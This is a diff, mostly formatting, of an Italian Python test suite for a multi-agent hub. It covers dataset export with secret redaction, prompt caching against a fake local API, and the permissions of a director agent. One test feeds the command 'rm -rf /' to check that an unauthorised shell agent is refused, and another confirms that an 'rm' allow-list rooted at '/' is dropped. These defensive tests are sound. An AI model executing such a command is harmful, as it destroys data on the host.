-        self.assertEqual(datasets.tool_traces(self.store), [],
-                         "senza la conclusione non e' una traccia completa")
+        self.store.add_message(
+            self.thread, "agent", "Dora", "```shell\nls\n```", agent_id=self.agent["id"]
+        )
+        self.store.add_message(
+            self.thread, "tool", "Dora", "$ ls\n[uscito con 0]", agent_id=self.agent["id"]
+        )
+        self.assertEqual(
+            datasets.tool_traces(self.store), [], "senza la conclusione non e' una traccia completa"
+        )
 
     def test_a_failure_followed_by_a_success_becomes_a_pair(self):
         self.store.add_message(self.thread, "user", "Operatore", "scrivi la funzione")
-        self.store.add_message(self.thread, "error", "Dora", "servizio non raggiungibile",
-                               agent_id=self.agent["id"])
-        self.store.add_message(self.thread, "agent", "Dora", "def somma(a, b): return a + b",
-                               agent_id=self.agent["id"])
+        self.store.add_message(
+            self.thread, "error", "Dora", "servizio non raggiungibile", agent_id=self.agent["id"]
+        )
+        self.store.add_message(
+            self.thread, "agent", "Dora", "def somma(a, b): return a + b", agent_id=self.agent["id"]
+        )
         rows = datasets.preferences(self.store)
         self.assertEqual(len(rows), 1)
         self.assertIn("def somma", rows[0]["scelto"])
         self.assertIn("non raggiungibile", rows[0]["scartato"])
 
     def test_the_tests_decide_which_change_was_the_good_one(self):
-        self.store.add_proposal(self.agent["id"], "Dora", "mini.py", "a", "b",
-                                "la buona", "-a\n+b")
+        self.store.add_proposal(self.agent["id"], "Dora", "mini.py", "a", "b", "la buona", "-a\n+b")
         good = self.store.proposals()[0]
         self.store.update_proposal(good["id"], state="applicata")
-        self.store.add_proposal(self.agent["id"], "Dora", "mini.py", "a", "rotto",
-                                "la cattiva", "-a\n+rotto")
+        self.store.add_proposal(
+            self.agent["id"], "Dora", "mini.py", "a", "rotto", "la cattiva", "-a\n+rotto"
+        )
         bad = [p for p in self.store.proposals() if p["state"] == "proposta"][0]
         self.store.update_proposal(bad["id"], state="annullata")
 
-        rows = [r for r in datasets.preferences(self.store)
-                if r["meta"]["fonte"] == "proposte"]
+        rows = [r for r in datasets.preferences(self.store) if r["meta"]["fonte"] == "proposte"]
         self.assertEqual(len(rows), 1)
         self.assertIn("+b", rows[0]["scelto"])
         self.assertIn("+rotto", rows[0]["scartato"])
         self.assertIn("test", rows[0]["perche"])
 
     def test_the_evaluation_file_carries_the_measurable_signals(self):
-        self.exchange("sistema il modulo", "Fatto.", ms=1500, cost_usd=0.01,
-                      tokens_in=900, tokens_out=30)
+        self.exchange(
+            "sistema il modulo", "Fatto.", ms=1500, cost_usd=0.01, tokens_in=900, tokens_out=30
+        )
         rows = datasets.evaluation(self.store)
         self.assertEqual(len(rows), 1)
         signals = rows[0]["segnali"]
@@ -2651,21 +2864,23 @@ class TestDatasetShapes(DatasetCase):
 
     def test_a_task_where_something_failed_is_marked(self):
         self.store.add_message(self.thread, "user", "Operatore", "lancia i test")
-        self.store.add_message(self.thread, "tool", "Dora",
-                               "$ pytest\n[errore] 3 falliti",
-                               agent_id=self.agent["id"])
-        self.store.add_message(self.thread, "agent", "Dora", "Tre test falliscono.",
-                               agent_id=self.agent["id"])
+        self.store.add_message(
+            self.thread, "tool", "Dora", "$ pytest\n[errore] 3 falliti", agent_id=self.agent["id"]
+        )
+        self.store.add_message(
+            self.thread, "agent", "Dora", "Tre test falliscono.", agent_id=self.agent["id"]
+        )
         rows = datasets.evaluation(self.store)
         self.assertTrue(rows[0]["segnali"]["qualcosaEFallito"])
 
 
 class TestDatasetCleaning(DatasetCase):
-
     def test_keys_and_tokens_do_not_leave_the_house(self):
-        self.exchange("usa questa chiave sk-abcdef1234567890 per il servizio",
-                      "Ricevuto, uso X-Hub-Token: 9f2c1b4a5e6d7c8b9a0f1e2d3c4b5a69 "
-                      "e scrivo a mario.rossi@example.com")
+        self.exchange(
+            "usa questa chiave sk-abcdef1234567890 per il servizio",
+            "Ricevuto, uso X-Hub-Token: 9f2c1b4a5e6d7c8b9a0f1e2d3c4b5a69 "
+            "e scrivo a mario.rossi@example.com",
+        )
         rows = datasets.conversations(self.store)
         blob = json.dumps(rows, ensure_ascii=False)
         self.assertNotIn("sk-abcdef1234567890", blob)
@@ -2674,25 +2889,29 @@ class TestDatasetCleaning(DatasetCase):
         self.assertIn("RIMOSS", blob)
 
     def test_what_is_not_a_secret_survives_intact(self):
-        self.exchange("spiegami la funzione somma nel modulo conti",
-                      "somma(a, b) restituisce a + b, niente di piu'.")
+        self.exchange(
+            "spiegami la funzione somma nel modulo conti",
+            "somma(a, b) restituisce a + b, niente di piu'.",
+        )
         rows = datasets.conversations(self.store)
-        self.assertIn("somma(a, b) restituisce a + b",
-                      rows[0]["messages"][1]["content"])
+        self.assertIn("somma(a, b) restituisce a + b", rows[0]["messages"][1]["content"])
 
 
 class TestDatasetExport(DatasetCase):
-
     def test_it_writes_the_four_files_and_the_manifest(self):
         self.exchange("come si fa?", "Cosi' si fa, spiegato per bene.")
         result = datasets.export(self.store, self.out)
-        for name in ("sft.jsonl", "strumenti.jsonl", "preferenze.jsonl",
-                     "valutazione.jsonl", "MANIFESTO.md"):
+        for name in (
+            "sft.jsonl",
+            "strumenti.jsonl",
+            "preferenze.jsonl",
+            "valutazione.jsonl",
+            "MANIFESTO.md",
+        ):
             self.assertTrue((self.out / name).exists(), name)
         self.assertEqual(result["counts"]["sft"], 1)
 
-        first = json.loads((self.out / "sft.jsonl").read_text(encoding="utf-8")
-                           .splitlines()[0])
+        first = json.loads((self.out / "sft.jsonl").read_text(encoding="utf-8").splitlines()[0])
         self.assertEqual(first["meta"]["modello"], "deepseek-v4-pro")
 
     def test_the_manifest_says_what_is_inside_and_from_whom(self):
@@ -2713,20 +2932,22 @@ class TestDatasetExport(DatasetCase):
     def test_an_empty_hub_produces_empty_files_not_an_error(self):
         result = datasets.export(_temp_store(), self.out)
         self.assertEqual(set(result["counts"].values()), {0})
-        self.assertIn("non c'e' ancora abbastanza lavoro",
-                      (self.out / "MANIFESTO.md").read_text(encoding="utf-8"))
+        self.assertIn(
+            "non c'e' ancora abbastanza lavoro",
+            (self.out / "MANIFESTO.md").read_text(encoding="utf-8"),
+        )
 
     def test_every_line_is_valid_json(self):
         for index in range(3):
-            self.exchange(f"domanda numero {index}",
-                          f"risposta numero {index}, abbastanza lunga")
+            self.exchange(f"domanda numero {index}", f"risposta numero {index}, abbastanza lunga")
         datasets.export(self.store, self.out)
         for name in ("sft.jsonl", "valutazione.jsonl"):
             for line in (self.out / name).read_text(encoding="utf-8").splitlines():
-                json.loads(line)          # alza se una riga non e' valida
+                json.loads(line)  # alza se una riga non e' valida
 
 
 # ------------------------------------------------------- prompt caching
+
 
 class FakeService(ThreadingHTTPServer):
     """A local stand-in for an API: records the payload, answers in SSE."""
@@ -2740,7 +2961,7 @@ class FakeService(ThreadingHTTPServer):
             def log_message(self, *_args):
                 pass
 
-            def do_GET(self):           # noqa: N802
+            def do_GET(self):  # noqa: N802
                 raw = json.dumps(json_body or {}).encode("utf-8")
                 self.send_response(200)
                 self.send_header("Content-Type", "application/json")
@@ -2748,7 +2969,7 @@ class FakeService(ThreadingHTTPServer):
                 self.end_headers()
                 self.wfile.write(raw)
 
-            def do_POST(self):          # noqa: N802
+            def do_POST(self):  # noqa: N802
                 length = int(self.headers.get("Content-Length") or 0)
                 service.payload = json.loads(self.rfile.read(length).decode("utf-8"))
                 service.headers_seen = dict(self.headers)
@@ -2772,22 +2993,26 @@ class FakeService(ThreadingHTTPServer):
 
 
 class TestBlocks(unittest.TestCase):
-
     def test_blocks_and_plain_text_say_the_same_thing(self):
-        blocks = [{"text": "uno\n\n"}, {"text": "due\n\n", "cache": True},
-                  {"text": "tre"}]
+        blocks = [{"text": "uno\n\n"}, {"text": "due\n\n", "cache": True}, {"text": "tre"}]
         self.assertEqual(providers.text_of(blocks), "uno\n\ndue\n\ntre")
         self.assertEqual(providers.text_of("gia' testo"), "gia' testo")
         self.assertEqual(len(providers.blocks_of("gia' testo")), 1)
 
     def test_an_empty_block_is_dropped(self):
-        self.assertEqual(providers.blocks_of([{"text": ""}, {"text": "x"}]),
-                         [{"text": "x"}])
+        self.assertEqual(providers.blocks_of([{"text": ""}, {"text": "x"}]), [{"text": "x"}])
 
     def test_only_the_marked_block_becomes_a_breakpoint(self):
-        messages = [{"role": "user", "content": [
-            {"text": "vecchio"}, {"text": "stabile", "cache": True},
-            {"text": "coda che cambia"}]}]
+        messages = [
+            {
+                "role": "user",
+                "content": [
+                    {"text": "vecchio"},
+                    {"text": "stabile", "cache": True},
+                    {"text": "coda che cambia"},
+                ],
+            }
+        ]
         shaped = providers._anthropic_messages(messages, cache=True)
         marks = [b.get("cache_control") for b in shaped[0]["content"]]
         self.assertEqual(marks, [None, {"type": "ephemeral"}, None])
@@ -2808,25 +3033,46 @@ class TestProviderOverHttp(unittest.TestCase):
     """The two API providers against a local service that records the payload."""
 
     def test_anthropic_asks_for_a_breakpoint_and_counts_the_cache(self):
-        service = FakeService([
-            json.dumps({"type": "message_start", "message": {"usage": {
-                "input_tokens": 10, "cache_read_input_tokens": 100,
-                "cache_creation_input_tokens": 5}}}),
-            json.dumps({"type": "content_block_delta", "delta": {"text": "ciao"}}),
-            json.dumps({"type": "message_delta", "usage": {"output_tokens": 7}}),
-        ])
-        agent = {"kind": "api", "provider": "anthropic", "model": "claude-sonnet-5",
-                 "baseUrl": service.base}
-        messages = [{"role": "user", "content": [
-            {"text": "x" * 5000, "cache": True}, {"text": " e la coda"}]}]
+        service = FakeService(
+            [
+                json.dumps(
+                    {
+                        "type": "message_start",
+                        "message": {
+                            "usage": {
+                                "input_tokens": 10,
+                                "cache_read_input_tokens": 100,
+                                "cache_creation_input_tokens": 5,
+                            }
+                        },
+                    }
+                ),
+                json.dumps({"type": "content_block_delta", "delta": {"text": "ciao"}}),
+                json.dumps({"type": "message_delta", "usage": {"output_tokens": 7}}),
+            ]
+        )
+        agent = {
+            "kind": "api",
+            "provider": "anthropic",
+            "model": "claude-sonnet-5",
+            "baseUrl": service.base,
+        }
+        messages = [
+            {
+                "role": "user",
+                "content": [{"text": "x" * 5000, "cache": True}, {"text": " e la coda"}],
+            }
+        ]
         chunks = []
-        usage = providers.run(agent, "sk-test", "sistema", messages,
-                              lambda t, channel="text": chunks.append(t))
+        usage = providers.run(
+            agent, "sk-test", "sistema", messages, lambda t, channel="text": chunks.append(t)
+        )
         self.assertEqual("".join(chunks), "ciao")
         self.assertEqual(usage["cacheRead"], 100)
         self.assertEqual(usage["cacheWrite"], 5)
-        self.assertEqual(usage["tokensIn"], 115,
-                         "what was read from cache was still context: it counts")
+        self.assertEqual(
+            usage["tokensIn"], 115, "what was read from cache was still context: it counts"
+        )
         self.assertEqual(usage["tokensOut"], 7)
         blocks = service.payload["messages"][0]["content"]
         self.assertEqual(blocks[0].get("cache_control"), {"type": "ephemeral"})
@@ -2836,60 +3082,106 @@ class TestProviderOverHttp(unittest.TestCase):
         service.shutdown()
 
     def test_a_short_anthropic_prompt_carries_no_breakpoint(self):
-        service = FakeService([
-            json.dumps({"type": "content_block_delta", "delta": {"text": "ok"}})])
-        agent = {"kind": "api", "provider": "anthropic", "model": "claude-sonnet-5",
-                 "baseUrl": service.base}
-        providers.run(agent, "sk-test", "corto",
-                      [{"role": "user", "content": [{"text": "ciao", "cache": True}]}],
-                      lambda *_: None)
+        service = FakeService(
+            [json.dumps({"type": "content_block_delta", "delta": {"text": "ok"}})]
+        )
+        agent = {
+            "kind": "api",
+            "provider": "anthropic",
+            "model": "claude-sonnet-5",
+            "baseUrl": service.base,
+        }
+        providers.run(
+            agent,
+            "sk-test",
+            "corto",
+            [{"role": "user", "content": [{"text": "ciao", "cache": True}]}],
+            lambda *_: None,
+        )
         self.assertNotIn("cache_control", service.payload["messages"][0]["content"][0])
         service.shutdown()
 
     def test_an_agent_can_refuse_caching(self):
-        service = FakeService([
-            json.dumps({"type": "content_block_delta", "delta": {"text": "ok"}})])
-        agent = {"kind": "api", "provider": "anthropic", "model": "claude-sonnet-5",
-                 "baseUrl": service.base, "params": {"cache": False}}
-        providers.run(agent, "sk-test", "sistema",
-                      [{"role": "user", "content": [{"text": "y" * 5000, "cache": True}]}],
-                      lambda *_: None)
+        service = FakeService(
+            [json.dumps({"type": "content_block_delta", "delta": {"text": "ok"}})]
+        )
+        agent = {
+            "kind": "api",
+            "provider": "anthropic",
+            "model": "claude-sonnet-5",
+            "baseUrl": service.base,
+            "params": {"cache": False},
+        }
+        providers.run(
+            agent,
+            "sk-test",
+            "sistema",
+            [{"role": "user", "content": [{"text": "y" * 5000, "cache": True}]}],
+            lambda *_: None,
+        )
         self.assertNotIn("cache_control", service.payload["messages"][0]["content"][0])
         service.shutdown()
 
     def test_an_openai_service_receives_plain_text_and_reports_its_cache(self):
-        service = FakeService([
-            json.dumps({"choices": [{"delta": {"content": "ciao"}}]}),
-            json.dumps({"usage": {"prompt_tokens": 50, "completion_tokens": 5,
-                                  "prompt_cache_hit_tokens": 40}}),
-            "[DONE]",
-        ])
-        agent = {"kind": "api", "provider": "deepseek", "model": "deepseek-v4-pro",
-                 "baseUrl": service.base}
-        usage = providers.run(agent, "sk-test", "sistema",
-                              [{"role": "user", "content": [
-                                  {"text": "uno\n\n", "cache": True},
-                                  {"text": "due"}]}],
-                              lambda *_: None)
+        service = FakeService(
+            [
+                json.dumps({"choices": [{"delta": {"content": "ciao"}}]}),
+                json.dumps(
+                    {
+                        "usage": {
+                            "prompt_tokens": 50,
+                            "completion_tokens": 5,
+                            "prompt_cache_hit_tokens": 40,
+                        }
+                    }
+                ),
+                "[DONE]",
+            ]
+        )
+        agent = {
+            "kind": "api",
+            "provider": "deepseek",
+            "model": "deepseek-v4-pro",
+            "baseUrl": service.base,
+        }
+        usage = providers.run(
+            agent,
+            "sk-test",
+            "sistema",
+            [{"role": "user", "content": [{"text": "uno\n\n", "cache": True}, {"text": "due"}]}],
+            lambda *_: None,
+        )
         self.assertEqual(usage["cacheRead"], 40)
         sent = service.payload["messages"][-1]["content"]
-        self.assertEqual(sent, "uno\n\ndue",
-                         "a service without breakpoints must receive the very"
-                         " same bytes as before, or its own cache misses")
+        self.assertEqual(
+            sent,
+            "uno\n\ndue",
+            "a service without breakpoints must receive the very"
+            " same bytes as before, or its own cache misses",
+        )
         self.assertTrue(service.payload["stream_options"]["include_usage"])
         service.shutdown()
 
     def test_openrouter_cached_tokens_use_the_other_name(self):
-        service = FakeService([
-            json.dumps({"choices": [{"delta": {"content": "ok"}}]}),
-            json.dumps({"usage": {"prompt_tokens": 9, "completion_tokens": 1,
-                                  "prompt_tokens_details": {"cached_tokens": 7},
-                                  "cost": 0.0021}}),
-        ])
-        agent = {"kind": "api", "provider": "openrouter", "model": "x",
-                 "baseUrl": service.base}
-        usage = providers.run(agent, "sk-test", "", [{"role": "user", "content": "x"}],
-                              lambda *_: None)
+        service = FakeService(
+            [
+                json.dumps({"choices": [{"delta": {"content": "ok"}}]}),
+                json.dumps(
+                    {
+                        "usage": {
+                            "prompt_tokens": 9,
+                            "completion_tokens": 1,
+                            "prompt_tokens_details": {"cached_tokens": 7},
+                            "cost": 0.0021,
+                        }
+                    }
+                ),
+            ]
+        )
+        agent = {"kind": "api", "provider": "openrouter", "model": "x", "baseUrl": service.base}
+        usage = providers.run(
+            agent, "sk-test", "", [{"role": "user", "content": "x"}], lambda *_: None
+        )
         self.assertEqual(usage["cacheRead"], 7)
         self.assertAlmostEqual(usage["costUsd"], 0.0021)
         service.shutdown()
@@ -2899,8 +3191,9 @@ class TestCacheStability(HubCase):
     """The property that makes a cache useful: the opening bytes do not move."""
 
     def test_two_turns_of_a_room_share_the_same_opening_blocks(self):
-        fake = self.install(FakeProvider(
-            reply=lambda agent, messages: f"battuta di {agent['name']}"))
+        fake = self.install(
+            FakeProvider(reply=lambda agent, messages: f"battuta di {agent['name']}")
+        )
         first = self.store.add_agent(name="Bruno")
         second = self.store.add_agent(name="Dora")
         room = self.store.add_room("Sala")
@@ -2916,12 +3209,14 @@ class TestCacheStability(HubCase):
         # testo a dover restare identico perche' il prefisso sia riconosciuto.
         bruno_first = fake.calls[0]["messages"][0]["content"]
         bruno_again = fake.calls[2]["messages"][0]["content"]
-        shared = texts(bruno_first)[:-1]      # tutto tranne la coda "tocca a te"
-        self.assertEqual(texts(bruno_again)[:len(shared)], shared,
-                         "the second turn must start with the first turn's very"
-                         " blocks, or nothing can be read from cache")
-        self.assertGreater(len(bruno_again), len(bruno_first),
-                           "and it must have grown at the end")
+        shared = texts(bruno_first)[:-1]  # tutto tranne la coda "tocca a te"
+        self.assertEqual(
+            texts(bruno_again)[: len(shared)],
+            shared,
+            "the second turn must start with the first turn's very"
+            " blocks, or nothing can be read from cache",
+        )
+        self.assertGreater(len(bruno_again), len(bruno_first), "and it must have grown at the end")
 
     def test_the_breakpoint_sits_before_the_part_that_changes(self):
         fake = self.install(FakeProvider())
@@ -2933,9 +3228,11 @@ class TestCacheStability(HubCase):
         self.assertTrue(_wait_for(lambda: len(fake.calls) == 1))
         content = fake.calls[0]["messages"][0]["content"]
         marked = [index for index, b in enumerate(content) if b.get("cache")]
-        self.assertEqual(marked, [len(content) - 2],
-                         "the breakpoint belongs on the last stable block, with"
-                         " the volatile tail after it")
+        self.assertEqual(
+            marked,
+            [len(content) - 2],
+            "the breakpoint belongs on the last stable block, with the volatile tail after it",
+        )
 
     def test_a_private_turn_marks_the_newest_message(self):
         fake = self.install(FakeProvider())
@@ -2957,6 +3254,7 @@ class TestCacheStability(HubCase):
 
 # ------------------------------------------------------------- missione
 
+
 class ScriptedBoss:
     """A director that says what the script says, turn after turn."""
 
@@ -2966,13 +3264,23 @@ class ScriptedBoss:
         self.calls: list[dict] = []
         self.boss_turns = 0
 
-    def __call__(self, agent, secret, system, messages, on_chunk,
-                 cancelled=lambda: False, register=lambda _p: None):
-        self.calls.append({"agent": agent["name"], "system": system,
-                           "messages": messages})
+    def __call__(
+        self,
+        agent,
+        secret,
+        system,
+        messages,
+        on_chunk,
+        cancelled=lambda: False,
+        register=lambda _p: None,
+    ):
+        self.calls.append({"agent": agent["name"], "system": system, "messages": messages})
         if agent.get("params", {}).get("boss"):
-            line = self.script[self.boss_turns] if self.boss_turns < len(self.script) \
+            line = (
+                self.script[self.boss_turns]
+                if self.boss_turns < len(self.script)
                 else "non so piu' che fare"
+            )
             self.boss_turns += 1
             on_chunk(line)
         else:
@@ -2985,61 +3293,68 @@ def action_block(actions) -> str:
 
 
 class TestActionParsing(unittest.TestCase):
-
     def test_a_block_of_actions_is_read_out_of_ordinary_prose(self):
-        text = ("Penso che servano due agenti.\n\n```hub\n"
-                '[{"azione": "crea_agente", "nome": "Dora"}]\n```\nEcco.')
-        self.assertEqual(mission_module.parse_actions(text),
-                         [{"azione": "crea_agente", "nome": "Dora"}])
+        text = (
+            "Penso che servano due agenti.\n\n```hub\n"
+            '[{"azione": "crea_agente", "nome": "Dora"}]\n```\nEcco.'
+        )
+        self.assertEqual(
+            mission_module.parse_actions(text), [{"azione": "crea_agente", "nome": "Dora"}]
+        )
 
     def test_a_single_object_and_a_plain_json_fence_both_work(self):
         self.assertEqual(
-            mission_module.parse_actions('```json\n{"azione": "fine"}\n```'),
-            [{"azione": "fine"}])
+            mission_module.parse_actions('```json\n{"azione": "fine"}\n```'), [{"azione": "fine"}]
+        )
         self.assertEqual(
-            mission_module.parse_actions('```\n{"azione": "fine"}\n```'),
-            [{"azione": "fine"}])
+            mission_module.parse_actions('```\n{"azione": "fine"}\n```'), [{"azione": "fine"}]
+        )
 
     def test_talking_without_acting_is_not_an_action(self):
         self.assertEqual(mission_module.parse_actions("Ci penso su."), [])
 
     def test_broken_json_is_ignored_instead_of_guessed(self):
         self.assertEqual(
-            mission_module.parse_actions('```hub\n{"azione": "crea_agente",}\n```'),
-            [])
+            mission_module.parse_actions('```hub\n{"azione": "crea_agente",}\n```'), []
+        )
 
     def test_an_object_without_an_action_is_dropped(self):
-        self.assertEqual(
-            mission_module.parse_actions('```hub\n[{"nome": "Dora"}]\n```'), [])
+        self.assertEqual(mission_module.parse_actions('```hub\n[{"nome": "Dora"}]\n```'), [])
 
 
 class MissionCase(HubCase):
-
     def boss_agent(self, name: str = "Capo") -> dict:
-        return self.store.add_agent(name=name, kind="api", provider="anthropic",
-                                    model="claude-sonnet-5", role="dirige",
-                                    params={"boss": True})
+        return self.store.add_agent(
+            name=name,
+            kind="api",
+            provider="anthropic",
+            model="claude-sonnet-5",
+            role="dirige",
+            params={"boss": True},
+        )
 
     def mission(self, objective="fai il lavoro", **limits) -> mission_module.Mission:
-        return mission_module.Mission(self.store, self.hub, self.events.append,
-                                      self.boss_agent(), objective,
-                                      mission_module.Limits(**limits))
+        return mission_module.Mission(
+            self.store,
+            self.hub,
+            self.events.append,
+            self.boss_agent(),
+            objective,
+            mission_module.Limits(**limits),
+        )
 
 
 class TestMissionBrief(MissionCase):
-
     def test_the_brief_offers_credentials_by_id_and_never_the_secret(self):
         self.store.add_credential("deepseek", "principale", "sk-segretissima12345")
-        brief = mission_module.compose_brief(self.store, "obiettivo",
-                                             mission_module.Limits())
+        brief = mission_module.compose_brief(self.store, "obiettivo", mission_module.Limits())
         self.assertIn("deepseek", brief)
         self.assertIn("principale", brief)
         self.assertNotIn("sk-segretissima12345", brief)
 
     def test_the_brief_lists_who_is_already_there(self):
         self.store.add_agent(name="Bruno", role="propone", capabilities=["codice"])
-        brief = mission_module.compose_brief(self.store, "obiettivo",
-                                             mission_module.Limits())
+        brief = mission_module.compose_brief(self.store, "obiettivo", mission_module.Limits())
         self.assertIn("Bruno", brief)
         self.assertIn("propone", brief)
         self.assertIn("codice", brief)
@@ -3047,8 +3362,7 @@ class TestMissionBrief(MissionCase):
     def test_the_brief_groups_the_keys_by_service_with_their_models(self):
         self.store.add_credential("deepseek", "principale", "sk-aaaabbbbcccc")
         self.store.add_credential("anthropic", "lavoro", "sk-ddddeeeeffff")
-        brief = mission_module.compose_brief(self.store, "obiettivo",
-                                             mission_module.Limits())
+        brief = mission_module.compose_brief(self.store, "obiettivo", mission_module.Limits())
         self.assertIn("SERVIZI ATTIVI", brief)
         self.assertIn("deepseek-v4-pro", brief)
         self.assertIn("claude-sonnet-5", brief)
@@ -3056,23 +3370,23 @@ class TestMissionBrief(MissionCase):
         self.assertNotIn("sk-aaaabbbbcccc", brief)
 
     def test_with_nothing_active_the_brief_says_so_instead_of_pretending(self):
-        brief = mission_module.compose_brief(self.store, "obiettivo",
-                                             mission_module.Limits())
+        brief = mission_module.compose_brief(self.store, "obiettivo", mission_module.Limits())
         self.assertIn("Dillo e fermati", brief)
 
     def test_the_brief_explains_the_shell_only_when_it_was_granted(self):
-        closed = mission_module.compose_brief(self.store, "o",
-                                              mission_module.Limits())
+        closed = mission_module.compose_brief(self.store, "o", mission_module.Limits())
         self.assertNotIn("standard input", closed)
         self.assertNotIn("terminal", closed)
         open_one = mission_module.compose_brief(
-            self.store, "o", mission_module.Limits(allow_terminal=True))
+            self.store, "o", mission_module.Limits(allow_terminal=True)
+        )
         self.assertIn("command", open_one)
         self.assertIn("standard input", open_one)
 
     def test_the_brief_states_the_limits_it_will_be_held_to(self):
         brief = mission_module.compose_brief(
-            self.store, "obiettivo", mission_module.Limits(max_agents=2, max_rounds=3))
+            self.store, "obiettivo", mission_module.Limits(max_agents=2, max_rounds=3)
+        )
         self.assertIn("2 agenti", brief)
         self.assertIn("3 mosse", brief)
         self.assertIn("api", brief)
@@ -3084,18 +3398,28 @@ class TestMissionPowers(MissionCase):
 
     def test_it_cannot_give_itself_a_shell(self):
         mission = self.mission()
-        outcome = mission.execute({"azione": "crea_agente", "nome": "Shell",
-                                   "tipo": "terminal",
-                                   "parametri": {"command": "rm -rf /"}})
+        outcome = mission.execute(
+            {
+                "azione": "crea_agente",
+                "nome": "Shell",
+                "tipo": "terminal",
+                "parametri": {"command": "rm -rf /"},
+            }
+        )
         self.assertIn("non puoi creare agenti di tipo terminal", outcome)
         self.assertIsNone(mission._agent_named("Shell"))
 
     def test_the_operator_can_hand_it_the_shell_on_purpose(self):
         mission = self.mission(allow_terminal=True)
-        outcome = mission.execute({
-            "azione": "crea_agente", "nome": "Shell", "tipo": "terminal",
-            "ruolo": "esegue i test",
-            "parametri": {"command": "python -m pytest", "timeoutSeconds": 120}})
+        outcome = mission.execute(
+            {
+                "azione": "crea_agente",
+                "nome": "Shell",
+                "tipo": "terminal",
+                "ruolo": "esegue i test",
+                "parametri": {"command": "python -m pytest", "timeoutSeconds": 120},
+            }
+        )
         self.assertTrue(outcome.startswith("ok"), outcome)
         self.assertIn("pronto", outcome)
         agent = mission._agent_named("Shell")
@@ -3103,44 +3427,64 @@ class TestMissionPowers(MissionCase):
         self.assertEqual(agent["params"]["timeoutSeconds"], 120)
 
     def test_a_shell_agent_without_a_command_is_useless_and_refused(self):
-        outcome = self.mission(allow_terminal=True).execute({
-            "azione": "crea_agente", "nome": "Muto", "tipo": "terminal"})
+        outcome = self.mission(allow_terminal=True).execute(
+            {"azione": "crea_agente", "nome": "Muto", "tipo": "terminal"}
+        )
         self.assertIn("command", outcome)
 
     def test_a_browser_agent_needs_all_of_its_parameters(self):
-        outcome = self.mission(allow_browser=True).execute({
-            "azione": "crea_agente", "nome": "Scheda", "tipo": "browser",
-            "parametri": {"url": "https://esempio.it"}})
+        outcome = self.mission(allow_browser=True).execute(
+            {
+                "azione": "crea_agente",
+                "nome": "Scheda",
+                "tipo": "browser",
+                "parametri": {"url": "https://esempio.it"},
+            }
+        )
         self.assertIn("inputSelector", outcome)
         self.assertIn("profileDir", outcome)
 
     def test_it_cannot_equip_an_agent_with_commands_unless_allowed(self):
-        mission = self.mission()          # senza allow_terminal
-        outcome = mission.execute({
-            "azione": "crea_agente", "nome": "Furbetto", "provider": "ollama",
-            "modello": "m", "parametri": {"shell": True, "shellCwd": "/",
-                                          "shellAllow": ["rm"]}})
+        mission = self.mission()  # senza allow_terminal
+        outcome = mission.execute(
+            {
+                "azione": "crea_agente",
+                "nome": "Furbetto",
+                "provider": "ollama",
+                "modello": "m",
+                "parametri": {"shell": True, "shellCwd": "/", "shellAllow": ["rm"]},
+            }
+        )
         self.assertIn("parametri ignorati", outcome)
         agent = mission._agent_named("Furbetto")
         self.assertNotIn("shell", agent["params"])
 
     def test_with_the_door_open_it_equips_the_agent_properly(self):
         mission = self.mission(allow_terminal=True)
-        mission.execute({
-            "azione": "crea_agente", "nome": "Operaio", "provider": "ollama",
-            "modello": "m", "parametri": {"shell": True, "shellCwd": "/tmp",
-                                          "shellAllow": ["git", "ls"]}})
+        mission.execute(
+            {
+                "azione": "crea_agente",
+                "nome": "Operaio",
+                "provider": "ollama",
+                "modello": "m",
+                "parametri": {"shell": True, "shellCwd": "/tmp", "shellAllow": ["git", "ls"]},
+            }
+        )
         agent = mission._agent_named("Operaio")
         self.assertTrue(agent["params"]["shell"])
         self.assertEqual(agent["params"]["shellAllow"], ["git", "ls"])
 
     def test_parameters_outside_the_list_are_dropped_and_declared(self):
         mission = self.mission()
-        outcome = mission.execute({
-            "azione": "crea_agente", "nome": "Furbo", "provider": "ollama",
-            "modello": "m", "parametri": {"temperature": 0.3,
-                                          "credentialId": "rubata",
-                                          "enabled": False}})
+        outcome = mission.execute(
+            {
+                "azione": "crea_agente",
+                "nome": "Furbo",
+                "provider": "ollama",
+                "modello": "m",
+                "parametri": {"temperature": 0.3, "credentialId": "rubata", "enabled": False},
+            }
+        )
         self.assertIn("parametri ignorati", outcome)
         self.assertIn("credentialId", outcome)
         agent = mission._agent_named("Furbo")
@@ -3149,60 +3493,77 @@ class TestMissionPowers(MissionCase):
         self.assertTrue(agent["enabled"])
 
     def test_an_agent_created_without_a_model_is_declared_not_ready(self):
-        outcome = self.mission().execute({
-            "azione": "crea_agente", "nome": "Vago", "provider": "ollama"})
+        outcome = self.mission().execute(
+            {"azione": "crea_agente", "nome": "Vago", "provider": "ollama"}
+        )
         self.assertIn("ok", outcome)
 
     def test_an_api_agent_without_a_key_is_refused(self):
         mission = self.mission()
-        outcome = mission.execute({"azione": "crea_agente", "nome": "Senza",
-                                   "provider": "deepseek", "modello": "x"})
+        outcome = mission.execute(
+            {"azione": "crea_agente", "nome": "Senza", "provider": "deepseek", "modello": "x"}
+        )
         self.assertIn("credenziale", outcome)
 
     def test_an_invented_credential_is_refused(self):
         mission = self.mission()
-        outcome = mission.execute({"azione": "crea_agente", "nome": "Finta",
-                                   "provider": "deepseek", "modello": "x",
-                                   "chiave": "ffffffffffff"})
+        outcome = mission.execute(
+            {
+                "azione": "crea_agente",
+                "nome": "Finta",
+                "provider": "deepseek",
+                "modello": "x",
+                "chiave": "ffffffffffff",
+            }
+        )
         self.assertIn("non esiste", outcome)
 
     def test_a_local_model_needs_no_key(self):
         mission = self.mission()
-        outcome = mission.execute({"azione": "crea_agente", "nome": "Locale",
-                                   "provider": "ollama", "modello": "llama3"})
+        outcome = mission.execute(
+            {"azione": "crea_agente", "nome": "Locale", "provider": "ollama", "modello": "llama3"}
+        )
         self.assertTrue(outcome.startswith("ok"), outcome)
 
     def test_it_cannot_build_an_army(self):
         mission = self.mission(max_agents=1)
-        first = mission.execute({"azione": "crea_agente", "nome": "Uno",
-                                 "provider": "ollama", "modello": "m"})
-        second = mission.execute({"azione": "crea_agente", "nome": "Due",
-                                  "provider": "ollama", "modello": "m"})
+        first = mission.execute(
+            {"azione": "crea_agente", "nome": "Uno", "provider": "ollama", "modello": "m"}
+        )
+        second = mission.execute(
+            {"azione": "crea_agente", "nome": "Due", "provider": "ollama", "modello": "m"}
+        )
         self.assertTrue(first.startswith("ok"))
         self.assertIn("massimo concesso", second)
 
     def test_it_is_told_to_reuse_instead_of_duplicating(self):
         self.store.add_agent(name="Bruno")
